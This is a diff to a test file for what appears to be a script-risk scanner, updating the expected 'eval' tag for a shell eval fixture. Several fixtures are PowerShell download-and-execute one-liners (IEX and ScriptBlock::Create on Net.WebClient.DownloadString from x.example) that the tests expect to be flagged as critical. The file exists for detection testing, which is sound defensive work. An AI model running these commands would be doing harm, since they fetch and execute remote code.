@@ -102,7 +102,7 @@ test('unsupported scripts: "Evaluating" and a PowerShell download that is only r
     ['fetch.ps1', "$data = (New-Object Net.WebClient).DownloadString('https://x.example/data.json')\n$data | ConvertFrom-Json\n", 'medium', []],
     ['run.ps1', "& ([scriptblock]::Create((New-Object Net.WebClient).DownloadString('https://x.example/a')))\n", 'critical', ['pipe_to_shell']],
     ['iex.ps1', "IEX (New-Object Net.WebClient).DownloadString('https://x.example/a')\n", 'critical', ['pipe_to_shell']],
-    ['e.sh', 'eval "$(cat ./generated)"\n', 'critical', []],
+    ['e.sh', 'eval "$(cat ./generated)"\n', 'critical', ['eval']],
     ['m.rb', "Foo.class_eval(File.read('patch.rb'))\n", 'critical', ['eval']],
     ['full.ps1', "$sb = [System.Management.Automation.ScriptBlock]::Create((New-Object Net.WebClient).DownloadString('https://x.example/a'))\n& $sb\n", 'critical', ['pipe_to_shell']]
   ]) {
